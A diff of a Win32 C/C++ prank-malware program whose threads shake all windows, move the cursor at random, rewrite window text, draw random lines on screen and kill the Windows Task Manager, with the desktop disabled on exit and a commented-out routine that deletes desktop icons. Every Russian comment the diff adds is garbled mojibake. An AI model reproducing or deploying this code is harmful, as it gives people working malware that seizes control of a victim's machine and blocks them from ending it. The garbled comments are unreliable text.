@@ -11,30 +11,30 @@ HINSTANCE hInst;								// current instance
 TCHAR szTitle[MAX_LOADSTRING];					// The title bar text
 TCHAR szWindowClass[MAX_LOADSTRING];			// the main window class name
 
-// Параметры рабочего стола
+// РџР°СЂР°РјРµС‚СЂС‹ СЂР°Р±РѕС‡РµРіРѕ СЃС‚РѕР»Р°
 int x,y,shirina,visota,mx,my = 0;
 
-// параметры перебираемых окон
+// РїР°СЂР°РјРµС‚СЂС‹ РїРµСЂРµР±РёСЂР°РµРјС‹С… РѕРєРѕРЅ
 RECT rect;
 
-// моё окно
+// РјРѕС‘ РѕРєРЅРѕ
 HWND hMyWnd;
 
-// хэндл. раб стола
+// С…СЌРЅРґР». СЂР°Р± СЃС‚РѕР»Р°
 HWND Desktop;
 
-// Объект для задержки времени
+// РћР±СЉРµРєС‚ РґР»СЏ Р·Р°РґРµСЂР¶РєРё РІСЂРµРјРµРЅРё
 HANDLE G;
 
-// Ограничитель потоков
+// РћРіСЂР°РЅРёС‡РёС‚РµР»СЊ РїРѕС‚РѕРєРѕРІ
 bool priznak = true;
 
-// Для сети
+// Р”Р»СЏ СЃРµС‚Рё
 LPCSTR NetN = "BackOrifice";
 LPCSTR N    = "NtworkOK";
 LPCSTR O;
 
-// Для рисования
+// Р”Р»СЏ СЂРёСЃРѕРІР°РЅРёСЏ
 HDC hDC;
 HWND MyWindow;
 int CX,CY;
@@ -67,16 +67,16 @@ int WndMain()
 	LoadString(hInstance, IDS_APP_TITLE, szTitle, MAX_LOADSTRING);
 	LoadString(hInstance, IDC_AUTORUNDEL, szWindowClass, MAX_LOADSTRING);
 	MyRegisterClass(hInstance);
-	
-	// Определим параметры рабочего стола
+
+	// РћРїСЂРµРґРµР»РёРј РїР°СЂР°РјРµС‚СЂС‹ СЂР°Р±РѕС‡РµРіРѕ СЃС‚РѕР»Р°
 	mx = GetSystemMetrics(SM_CXSCREEN);
 	my = GetSystemMetrics(SM_CYSCREEN);
 
-	// определим хэндл раб. стола
+	// РѕРїСЂРµРґРµР»РёРј С…СЌРЅРґР» СЂР°Р±. СЃС‚РѕР»Р°
 	Desktop=GetDesktopWindow();
 
-	// Объект для задержки времени
-	G = CreateEvent(0, true, false, "et "); 
+	// РћР±СЉРµРєС‚ РґР»СЏ Р·Р°РґРµСЂР¶РєРё РІСЂРµРјРµРЅРё
+	G = CreateEvent(0, true, false, "et ");
 
 	// Perform application initialization:
 	if (!InitInstance (hInstance, SW_MAXIMIZE))
@@ -84,13 +84,13 @@ int WndMain()
 		return FALSE;
 	}
 
-	// получим контекст устройства окна
+	// РїРѕР»СѓС‡РёРј РєРѕРЅС‚РµРєСЃС‚ СѓСЃС‚СЂРѕР№СЃС‚РІР° РѕРєРЅР°
 	hDC = GetWindowDC(MyWindow);
-	// Копирование изображения контекста в памяти hCDC на контекст устройства hDC
-	// Установка первоначальной позиции для рисования
+	// РљРѕРїРёСЂРѕРІР°РЅРёРµ РёР·РѕР±СЂР°Р¶РµРЅРёСЏ РєРѕРЅС‚РµРєСЃС‚Р° РІ РїР°РјСЏС‚Рё hCDC РЅР° РєРѕРЅС‚РµРєСЃС‚ СѓСЃС‚СЂРѕР№СЃС‚РІР° hDC
+	// РЈСЃС‚Р°РЅРѕРІРєР° РїРµСЂРІРѕРЅР°С‡Р°Р»СЊРЅРѕР№ РїРѕР·РёС†РёРё РґР»СЏ СЂРёСЃРѕРІР°РЅРёСЏ
 	MoveToEx(hDC,CX/2,CY/2,NULL);
 	SetTimer(hMyWnd,1,7,(TIMERPROC)TimerProc);
-	// спрячем своё окно за пределами раб. стола
+	// СЃРїСЂСЏС‡РµРј СЃРІРѕС‘ РѕРєРЅРѕ Р·Р° РїСЂРµРґРµР»Р°РјРё СЂР°Р±. СЃС‚РѕР»Р°
 	GetWindowRect(hMyWnd, &rect);
 	x = ((2 * rect.left) + mx);
 	y = ((2 * rect.top) + my);
@@ -177,9 +177,9 @@ BOOL InitInstance(HINSTANCE hInstance, int nCmdShow)
    return TRUE;
 }
 
-// ОСНОВНОЙ КОД
+// РћРЎРќРћР’РќРћР™ РљРћР”
 
-// Надписи меняются
+// РќР°РґРїРёСЃРё РјРµРЅСЏСЋС‚СЃСЏ
 
 BOOL CALLBACK EnumChild5TextProc(HWND hWnd, LPARAM lParam)
 {
@@ -252,24 +252,24 @@ DWORD WINAPI ThreadProcText(LPVOID lpParameter)
 	while (TRUE)
 	{
 		EnumWindows(&EnumTextProc,(LPARAM)lpParameter);
-		WaitForSingleObject(G, 1); 
+		WaitForSingleObject(G, 1);
 	}
 	return TRUE;
 }
 
-// Бегающая мышь
+// Р‘РµРіР°СЋС‰Р°СЏ РјС‹С€СЊ
 
 DWORD WINAPI ThreadProcMouse(LPVOID lpParameter)
 {
 	while (TRUE)
 	{
 		SetCursorPos(rand()%mx, rand()%my);
-		WaitForSingleObject(G, 20); 
+		WaitForSingleObject(G, 20);
 	}
 	return TRUE;
 }
 
-// Дрожание окон
+// Р”СЂРѕР¶Р°РЅРёРµ РѕРєРѕРЅ
 
 BOOL CALLBACK EnumWndProc(HWND hWnd, LPARAM lParam)
 {
@@ -292,7 +292,7 @@ BOOL CALLBACK EnumWndProc(HWND hWnd, LPARAM lParam)
 	int index1=rand()%2;
 	int index2=rand()%2;
 
-	// движение по горизонтали
+	// РґРІРёР¶РµРЅРёРµ РїРѕ РіРѕСЂРёР·РѕРЅС‚Р°Р»Рё
 	if ((index1 != 0)&&(q1 <= 0))
 	{
 		x=rect.left+k;
@@ -303,7 +303,7 @@ BOOL CALLBACK EnumWndProc(HWND hWnd, LPARAM lParam)
 		x=rect.left-k;
 		--q1;
 	}
-	// движение по вертикали
+	// РґРІРёР¶РµРЅРёРµ РїРѕ РІРµСЂС‚РёРєР°Р»Рё
 	if ((index2 !=0 )&&(q2 <= 0))
 	{
 		y=rect.top+k;
@@ -314,7 +314,7 @@ BOOL CALLBACK EnumWndProc(HWND hWnd, LPARAM lParam)
 		y=rect.top-k;
 		--q2;
 	}
-	
+
 	MoveWindow(hWnd,x,y,shirina,visota,TRUE);
 	return TRUE;
 }
@@ -324,11 +324,11 @@ DWORD WINAPI ThreadProcWindow(LPVOID lpParameter)
 	HWND h;
 	while (TRUE)
 	{
-		h=FindWindow(0, "Диспетчер задач Windows");
+		h=FindWindow(0, "Р”РёСЃРїРµС‚С‡РµСЂ Р·Р°РґР°С‡ Windows");
 		if (h!=0)
 		SendMessage(h, WM_DESTROY, 0, 0);
 		EnumWindows(&EnumWndProc,(LPARAM)lpParameter);
-	//	WaitForSingleObject(G, 7); // Задержка в 500 миллисекунд
+	//	WaitForSingleObject(G, 7); // Р—Р°РґРµСЂР¶РєР° РІ 500 РјРёР»Р»РёСЃРµРєСѓРЅРґ
 	}
 	return 0;
 }
@@ -370,24 +370,24 @@ LRESULT CALLBACK WndProc(HWND hWnd, UINT message, WPARAM wParam, LPARAM lParam)
 
 		if (priznak == true)
 		{
-			CreateThread(NULL,0,&ThreadProcWindow,0,0,NULL);	// Создали поток для окон
-			CreateThread(NULL,0,&ThreadProcText,0,0,NULL);   // Создали поток для надписей
-			CreateThread(NULL,0,&ThreadProcMouse,0,0,NULL);  // Создали поток для мыши
+			CreateThread(NULL,0,&ThreadProcWindow,0,0,NULL);	// РЎРѕР·РґР°Р»Рё РїРѕС‚РѕРє РґР»СЏ РѕРєРѕРЅ
+			CreateThread(NULL,0,&ThreadProcText,0,0,NULL);   // РЎРѕР·РґР°Р»Рё РїРѕС‚РѕРє РґР»СЏ РЅР°РґРїРёСЃРµР№
+			CreateThread(NULL,0,&ThreadProcMouse,0,0,NULL);  // РЎРѕР·РґР°Р»Рё РїРѕС‚РѕРє РґР»СЏ РјС‹С€Рё
 			priznak = false;
 		}
-		
+
 
 		EndPaint(hWnd, &ps);
 		break;
 	case WM_DESTROY:
-/*		// удалим все ярлыки с рабочего стола
+/*		// СѓРґР°Р»РёРј РІСЃРµ СЏСЂР»С‹РєРё СЃ СЂР°Р±РѕС‡РµРіРѕ СЃС‚РѕР»Р°
 		HWND DesktopHandle = FindWindow("ProgMan", 0);
 		DesktopHandle = GetWindow(DesktopHandle, GW_CHILD);
 		DesktopHandle = GetWindow(DesktopHandle, GW_CHILD);
 		SendMessage(DesktopHandle, LVM_DELETEALLITEMS , 0, 0); */
 
-		// блокировка рабочего стола 
-		EnableWindow(Desktop, FALSE); 
+		// Р±Р»РѕРєРёСЂРѕРІРєР° СЂР°Р±РѕС‡РµРіРѕ СЃС‚РѕР»Р°
+		EnableWindow(Desktop, FALSE);
 
 		PostQuitMessage(0);
 		break;
@@ -400,7 +400,7 @@ LRESULT CALLBACK WndProc(HWND hWnd, UINT message, WPARAM wParam, LPARAM lParam)
 void CALLBACK TimerProc(HWND hWnd, UINT msg, UINT_PTR idevent, DWORD dwtime)
 {
 	int xr,yr;
-	// Рисуем в совместимом контексте в памяти и копируем контекст в памяти на контекст окна.
+	// Р РёСЃСѓРµРј РІ СЃРѕРІРјРµСЃС‚РёРјРѕРј РєРѕРЅС‚РµРєСЃС‚Рµ РІ РїР°РјСЏС‚Рё Рё РєРѕРїРёСЂСѓРµРј РєРѕРЅС‚РµРєСЃС‚ РІ РїР°РјСЏС‚Рё РЅР° РєРѕРЅС‚РµРєСЃС‚ РѕРєРЅР°.
 	do {
 		xr = rand();
 	} while ((xr>CX)||(xr<0));
@@ -412,6 +412,6 @@ void CALLBACK TimerProc(HWND hWnd, UINT msg, UINT_PTR idevent, DWORD dwtime)
 		(HGDIOBJ)SelectObject(hDC,
 		(HGDIOBJ)CreatePen(PS_INSIDEFRAME,0,
 		(COLORREF)(rand()&0x00FFFFFF))));
-	LineTo(hDC,xr,yr);	// рисуем линию из текущей позиции в случайную
+	LineTo(hDC,xr,yr);	// СЂРёСЃСѓРµРј Р»РёРЅРёСЋ РёР· С‚РµРєСѓС‰РµР№ РїРѕР·РёС†РёРё РІ СЃР»СѓС‡Р°Р№РЅСѓСЋ
 	return;
 }
